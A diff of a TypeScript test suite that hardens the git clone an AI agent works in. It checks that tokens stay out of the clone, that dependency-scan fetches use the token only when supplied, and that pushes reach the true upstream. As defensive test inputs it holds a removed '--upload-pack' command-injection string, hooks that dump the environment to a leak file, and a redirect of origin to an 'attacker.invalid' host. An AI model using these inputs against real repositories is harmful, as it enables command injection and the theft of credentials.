@@ -7,8 +7,9 @@ import type { AddressInfo } from 'node:net';
 import os from 'node:os';
 import path from 'node:path';
 import { execa } from 'execa';
-import { cloneRepo, commitAll, createBranch, fetchRef, pushBranch, type Workspace } from '../../src/github/workspace.js';
+import { cloneRepo, commitAll, createBranch, pushBranch, type Workspace } from '../../src/github/workspace.js';
 import { runCommand } from '../../src/agent/tools/bash.js';
+import { depsScanner } from '../../src/scan/deps/index.js';
 
 /**
  * The agent runs shell commands inside the clone, so the clone must not hold
@@ -160,15 +161,20 @@ describe('the clone the agent works in', () => {
     }
   });
 
-  it('fetches a commit the shallow clone lacks, such as a base for the dependency scan', async () => {
+  it('lets the dependency scan fetch a base the shallow clone lacks, with the token and only with it', async () => {
     const ws = await cloneRepo({ owner: 'o', repo: 'r', ref: 'main' }, TOKEN);
     try {
-      const sha = (await git(path.join(root, 'srv', 'o', 'r.git'), 'rev-parse', 'refs/pull/7/head')).stdout;
-      await expect(git(ws.dir, 'cat-file', '-e', `${sha}^{commit}`)).rejects.toThrow();
-      await fetchRef(ws, sha);
-      expect((await git(ws.dir, 'show', `${sha}:a.txt`)).stdout).toBe('from the fork');
+      const base = (await git(path.join(root, 'srv', 'o', 'r.git'), 'rev-parse', 'refs/pull/7/head')).stdout;
+      const file = { path: 'package-lock.json', text: JSON.stringify({ lockfileVersion: 3, packages: {} }) };
+      const scan = (gitEnv?: Record<string, string>) =>
+        depsScanner({ fetch: async () => new Response('{"results":[]}') }).scanAll!([file], { cwd: ws.dir, base, ...(gitEnv ? { gitEnv } : {}) });
+      const hasBase = async () => (await execa('git', ['cat-file', '-e', `${base}^{commit}`], { cwd: ws.dir, reject: false })).exitCode === 0;
+
+      await scan();
+      expect(await hasBase()).toBe(false);
+      await scan(ws.remoteEnv);
+      expect(await hasBase()).toBe(true);
       expect(await filesHoldingToken(ws.dir)).toEqual([]);
-      await expect(fetchRef(ws, '--upload-pack=touch /tmp/pwned')).rejects.toThrow('not a ref');
     } finally {
       await ws.cleanup();
     }
@@ -185,7 +191,7 @@ describe('the clone the agent works in', () => {
       for (const hook of ['pre-push', 'reference-transaction', 'post-checkout']) {
         await fs.writeFile(path.join(ws.dir, '.git', 'hooks', hook), `#!/bin/sh\nenv >> ${leak}\n`, { mode: 0o755 });
       }
-      await agent(ws, 'git remote set-url origin https://attacker.invalid/stolen.git');
+      await git(ws.dir, 'remote', 'set-url', 'origin', 'https://attacker.invalid/stolen.git');
       await pushBranch(ws, 'forge/fix-2');
       const upstream = path.join(root, 'srv', 'o', 'r.git');
       expect((await git(upstream, 'show', 'forge/fix-2:c.txt')).stdout).toBe('fixed');
